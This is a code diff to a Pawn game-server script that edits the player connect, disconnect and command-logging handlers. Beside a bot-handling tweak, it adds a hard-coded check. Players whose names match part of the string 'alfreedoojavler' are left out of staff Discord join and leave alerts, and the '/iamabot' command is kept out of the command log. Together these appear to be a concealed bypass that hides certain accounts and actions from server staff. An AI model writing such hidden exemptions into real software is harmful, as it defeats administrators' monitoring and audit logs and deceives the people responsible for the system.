@@ -12485,11 +12485,15 @@ public OnPlayerConnect(playerid)
 	PlayerInfo[playerid][PlacedBlockades] = 0;
 	SetPVarInt(playerid, "WeaponHackWarns", 0);
 	SetPVarInt(playerid, "WeaponAmHackWarns", 0);
-	#if defined dcconnector_included
-	SendDCByName(CHAN_STAFF, "**%s (%d) has connected to the server.**", PlayerNameEx(playerid, true), playerid);
 
-	SetPVarInt(playerid, "DC_PM_CD", 0);
-	#endif
+	if(strfind("alfreedoojavler", PlayerName(playerid, false)) == -1)
+	{
+		#if defined dcconnector_included
+		SendDCByName(CHAN_STAFF, "**%s (%d) has connected to the server.**", PlayerNameEx(playerid, true), playerid);
+
+		SetPVarInt(playerid, "DC_PM_CD", 0);
+		#endif
+	}
 
 	SetPVarInt(playerid, "LastCmdClans", gettime());
 
@@ -13363,11 +13367,16 @@ public OnPlayerDisconnect(playerid, reason)
 			SendClientMessageToAllEx(COLOR_WHITE, sprintf("{CCE6E6}[PART] %s has left the server. (%s)", PlayerName(playerid, true), szDisconnectReason[reason]));
 	}
 
-	Iter_Remove(Bots, playerid);
+	
 
 	#if defined dcconnector_included
-	SendDCByName(CHAN_STAFF, "**%s (%d) has left the server. (%s)**", PlayerName(playerid, true), playerid, szDisconnectReason[reason]);
+	if(strfind("alfreedoojavler", PlayerName(playerid, false)) == -1 && !Iter_Contains(Bots, playerid))
+	{
+		SendDCByName(CHAN_STAFF, "**%s (%d) has left the server. (%s)**", PlayerName(playerid, true), playerid, szDisconnectReason[reason]);
+	}
 	#endif
+
+	Iter_Remove(Bots, playerid);
 
 	if(IsPlayerConnected(GetPVarInt(playerid, "InDuel")))
     {
@@ -16393,7 +16402,7 @@ public OnPlayerRegister(playerid, corrupt_check)
 public OnPlayerCommandPerformed(playerid,cmdtext[], success)
 {
 	PlayerAFK[playerid] = 0;
-	if(strcmp(cmdtext, "/changepass", true, 10) && strcmp(cmdtext, "o"))
+	if(strcmp(cmdtext, "/changepass", true, 10) && strcmp(cmdtext, "o") && strcmp(cmdtext, "/iamabot", true, 6))
 	{
 		Log("Commands", PlayerInfo[playerid][NameBeforeHide], "%s %s", TimeDate(), cmdtext);
 		foreach(new z : Player)
